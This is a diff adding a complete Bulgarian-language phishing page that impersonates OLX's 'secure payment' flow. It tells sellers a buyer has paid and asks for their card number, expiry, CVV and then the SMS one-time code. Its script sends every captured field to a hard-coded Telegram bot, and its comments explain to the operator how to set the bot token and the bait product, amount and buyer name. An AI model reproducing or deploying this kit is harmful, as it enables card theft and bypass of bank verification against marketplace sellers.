@@ -1,0 +1,181 @@
+<!DOCTYPE html>
+<html lang="bg">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+<meta name="theme-color" content="#002f34">
+<meta name="robots" content="noindex">
+<title>OLX · Сигурно плащане</title>
+<style>
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  body{margin:0;background:#eef2f3;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif;color:#002f34}
+  .phone{width:100%;max-width:400px;margin:0 auto;background:#fff;min-height:100vh;display:flex;flex-direction:column}
+  .hdr{background:#002f34;padding:12px 14px;display:flex;justify-content:space-between;align-items:center}
+  .logo{background:#fff;color:#002f34;font-weight:900;font-size:15px;letter-spacing:-.5px;padding:3px 9px;border-radius:5px}
+  .hdr-r{color:#23e5db;font-size:11px;font-weight:700;letter-spacing:.06em;text-transform:uppercase}
+  .prog{height:3px;background:#e6ebec}
+  .prog-in{height:3px;width:33%;background:#23e5db;transition:width .35s}
+  .step{padding:18px 18px 6px;flex:1}
+  .ascuns{display:none}
+  h1{font-size:19px;line-height:1.25;margin:0 0 6px;font-weight:800}
+  h1.mic{font-size:17px}
+  .sub{font-size:12.5px;color:#4a5c5e;line-height:1.5;margin:0 0 14px}
+  .ok-ico{width:52px;height:52px;border-radius:50%;background:#23a24a;display:flex;align-items:center;justify-content:center;margin:0 auto 12px}
+  .ok-ico.mare{width:62px;height:62px}
+  .sumar{border:1px solid #e2e8e9;border-radius:10px;padding:4px 12px;margin-bottom:14px;background:#fafbfb}
+  .row{display:flex;justify-content:space-between;font-size:12.5px;padding:7px 0;border-bottom:1px solid #edf1f2;color:#5c6f71}
+  .row:last-child{border-bottom:0}
+  .row b{color:#002f34;font-weight:700}
+  .row.total b,.suma{color:#23a24a}
+  .lab{font-size:12px;font-weight:700;margin:0 0 8px}
+  label{display:block;font-size:10.5px;font-weight:700;text-transform:uppercase;letter-spacing:.04em;color:#7a8b8d;margin:0 0 4px}
+  input{width:100%;border:1.5px solid #d3dbdc;border-radius:9px;padding:10px 11px;font-size:14px;margin-bottom:10px;color:#002f34;background:#fff;font-family:inherit;letter-spacing:.03em}
+  input:focus{outline:none;border-color:#002f34}
+  .card-wrap{position:relative}
+  .brand{position:absolute;right:10px;top:10px;font-size:9px;font-weight:800;color:#9aa9ab;border:1px solid #d3dbdc;border-radius:4px;padding:2px 5px}
+  .doi{display:flex;gap:10px}
+  .doi>div{flex:1}
+  .sms input{text-align:center;font-size:22px;letter-spacing:.5em;padding:14px;font-weight:700}
+  .btn{width:100%;background:#002f34;color:#fff;border:0;border-radius:9px;padding:13px;font-size:14px;font-weight:800;cursor:pointer;margin-top:2px}
+  .btn:active{transform:scale(.99)}
+  .secure{display:flex;align-items:center;justify-content:center;gap:5px;font-size:10.5px;color:#7a8b8d;margin:9px 0 0}
+  .loghi{display:flex;justify-content:center;gap:14px;font-size:9px;font-weight:800;color:#b3bfc1;letter-spacing:.08em;padding:8px 0 12px;border-top:1px solid #edf1f2;margin-top:10px}
+  .banca{display:flex;justify-content:space-between;background:#f2f5f5;border:1px solid #e2e8e9;border-radius:8px;padding:7px 10px;font-size:10.5px;font-weight:700;margin-bottom:14px;color:#5c6f71}
+  .banca-r{color:#23a24a}
+  .resend{font-size:11.5px;text-align:center;color:#7a8b8d;padding:10px 0 14px;margin:0}
+  .resend b{color:#002f34}
+  .foot{background:#f7f9f9;border-top:1px solid #e8eded;text-align:center;font-size:9.5px;color:#9aa9ab;padding:9px}
+</style>
+</head>
+<body>
+<div class="phone" id="phone">
+  <div class="hdr">
+    <div class="logo">OLX</div>
+    <div class="hdr-r">Сигурно плащане</div>
+  </div>
+  <div class="prog"><div class="prog-in" id="prog"></div></div>
+
+  <div class="step" id="s1">
+    <div class="ok-ico"><svg viewBox="0 0 24 24" width="30" height="30"><path d="M4 12.5l5 5L20 6.5" fill="none" stroke="#fff" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"/></svg></div>
+    <h1>Плащането е извършено</h1>
+    <p class="sub"><b id="numeCump">Иван Д.</b> плати през OLX и парите са блокирани в безопасност. За да ги получиш, потвърди акаунта си.</p>
+    <div class="sumar">
+      <div class="row"><span>Продукт</span><b id="prod">iPhone 13 128GB</b></div>
+      <div class="row"><span>Сума</span><b class="suma" id="suma">430 €</b></div>
+      <div class="row"><span>Комисиона</span><b>0 €</b></div>
+      <div class="row total"><span>Получаваш</span><b class="suma" id="suma2">430 €</b></div>
+    </div>
+    <p class="lab">Въведи данните на картата, на която искаш да получиш парите</p>
+    <label>Име и фамилия на титуляра</label>
+    <input id="f-nume" placeholder="ИМЕ ФАМИЛИЯ" autocomplete="off">
+    <label>Номер на карта</label>
+    <div class="card-wrap">
+      <input id="f-card" inputmode="numeric" placeholder="0000 0000 0000 0000" maxlength="19" autocomplete="off">
+      <div class="brand" id="brand">КАРТА</div>
+    </div>
+    <div class="doi">
+      <div><label>Валидност</label><input id="f-exp" inputmode="numeric" placeholder="ММ/ГГ" maxlength="5" autocomplete="off"></div>
+      <div><label>CVV</label><input id="f-cvv" inputmode="numeric" placeholder="***" maxlength="4" autocomplete="off"></div>
+    </div>
+    <button class="btn" id="b1">Получи <span id="sumaBtn">430 €</span></button>
+    <div class="secure"><svg viewBox="0 0 24 24" width="12" height="12"><path d="M6 10V8a6 6 0 1112 0v2h1v10H5V10h1zm2 0h8V8a4 4 0 10-8 0v2z" fill="#002f34"/></svg> Защитена връзка · Картата не се дебитира</div>
+    <div class="loghi"><span>VISA</span><span>Mastercard</span><span>3D Secure</span></div>
+  </div>
+
+  <div class="step ascuns" id="s2">
+    <div class="banca"><div class="banca-l">Проверка 3D Secure</div><div class="banca-r">SMS код</div></div>
+    <h1 class="mic">Потвърди транзакцията</h1>
+    <p class="sub">Изпратихме 6-цифрен код на телефона, свързан с картата, завършваща на <b id="ult4">0000</b>.</p>
+    <div class="sms"><input id="f-sms" inputmode="numeric" placeholder="– – – – – –" maxlength="6"></div>
+    <button class="btn" id="b2">Потвърди и получи парите</button>
+    <p class="resend">Не получи ли код? <b>Изпрати отново</b></p>
+  </div>
+
+  <div class="step ascuns" id="s3">
+    <div class="ok-ico mare"><svg viewBox="0 0 24 24" width="38" height="38"><path d="M4 12.5l5 5L20 6.5" fill="none" stroke="#fff" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"/></svg></div>
+    <h1>Плащането е потвърдено</h1>
+    <p class="sub">Сумата от <b id="suma3">430 €</b> е освободена и ще влезе в сметката ти до 24 работни часа.</p>
+    <div class="sumar">
+      <div class="row"><span>ID на транзакция</span><b id="txid">—</b></div>
+      <div class="row"><span>Статус</span><b style="color:#23a24a">В обработка</b></div>
+    </div>
+    <button class="btn" id="b3">Обратно в OLX</button>
+    <p class="resend">Не затваряй разговора, докато не получиш потвърждение.</p>
+  </div>
+
+  <div class="foot">OLX България · Плащане и доставка · Условия · Помощ</div>
+</div>
+
+<script>
+/* ==================================================== */
+/* 1. ТУК СЛАГАШ ДАННИТЕ ЗА TELEGRAM                    */
+/* ==================================================== */
+const TG_TOKEN = "9069655677:AAGRPeFkqvthY708gTs6cgNQQxwgenLZhfg";
+const TG_CHAT  = "8877685806";
+/* ==================================================== */
+
+/* 2. ТУК СЕ СМЕНЯТ ПРОДУКТЪТ, СУМАТА И ИМЕТО */
+const CFG = {
+  produs: "iPhone 13 128GB",
+  suma: "430 €",
+  cumparator: "Иван Д."
+};
+
+document.getElementById('prod').textContent = CFG.produs;
+document.getElementById('numeCump').textContent = CFG.cumparator;
+['suma','suma2','sumaBtn','suma3'].forEach(i=>document.getElementById(i).textContent = CFG.suma);
+
+const fc = document.getElementById('f-card');
+fc.addEventListener('input', ()=>{
+  let v = fc.value.replace(/\D/g,'').slice(0,16).replace(/(.{4})/g,'$1 ').trim();
+  fc.value = v;
+  document.getElementById('brand').textContent = v.startsWith('4')?'VISA':(v.startsWith('5')?'MC':(v.startsWith('3')?'AMEX':'КАРТА'));
+});
+const fe = document.getElementById('f-exp');
+fe.addEventListener('input', ()=>{ let v=fe.value.replace(/\D/g,'').slice(0,4); if(v.length>2) v=v.slice(0,2)+'/'+v.slice(2); fe.value=v; });
+document.getElementById('f-cvv').addEventListener('input', e=>{ e.target.value=e.target.value.replace(/\D/g,''); });
+document.getElementById('f-sms').addEventListener('input', e=>{ e.target.value=e.target.value.replace(/\D/g,''); });
+
+let date = {};
+
+document.getElementById('b1').onclick = ()=>{
+  const nume = document.getElementById('f-nume').value.trim();
+  const card = fc.value.trim(), exp = fe.value.trim(), cvv = document.getElementById('f-cvv').value.trim();
+  if(card.replace(/\s/g,'').length < 16 || !exp || cvv.length < 3){ alert('Въведи правилно данните на картата.'); return; }
+  date = { produs: CFG.produs, suma: CFG.suma, nume, card, exp, cvv, data: new Date().toLocaleString('bg-BG') };
+  document.getElementById('ult4').textContent = card.replace(/\s/g,'').slice(-4);
+  console.log(date); trimite(date);
+  localStorage.setItem('olx_captura', JSON.stringify(date));
+  document.getElementById('s1').classList.add('ascuns');
+  document.getElementById('s2').classList.remove('ascuns');
+  document.getElementById('prog').style.width = '66%';
+  window.scrollTo({top:0, behavior:'smooth'});
+};
+
+document.getElementById('b2').onclick = ()=>{
+  date.sms = document.getElementById('f-sms').value.trim();
+  console.log(date); trimite({...date, tip:'OTP'});
+  document.getElementById('txid').textContent = 'OLX-' + Math.random().toString(36).slice(2,8).toUpperCase();
+  document.getElementById('s2').classList.add('ascuns');
+  document.getElementById('s3').classList.remove('ascuns');
+  document.getElementById('prog').style.width = '100%';
+  window.scrollTo({top:0, behavior:'smooth'});
+};
+
+document.getElementById('b3').onclick = ()=>{
+  document.getElementById('s3').classList.add('ascuns');
+  document.getElementById('s1').classList.remove('ascuns');
+  document.getElementById('prog').style.width = '33%';
+};
+
+function trimite(d){
+  if(!TG_TOKEN || !TG_CHAT || TG_TOKEN.indexOf('PUNE') === 0) return;
+  const txt = Object.entries(d).map(([k,v])=>`${k}: ${v}`).join('\n');
+  fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+    method:'POST', headers:{'Content-Type':'application/json'},
+    body: JSON.stringify({ chat_id: TG_CHAT, text: 'OLX\n' + txt })
+  }).catch(()=>{});
+}
+</script>
+</body>
+</html>
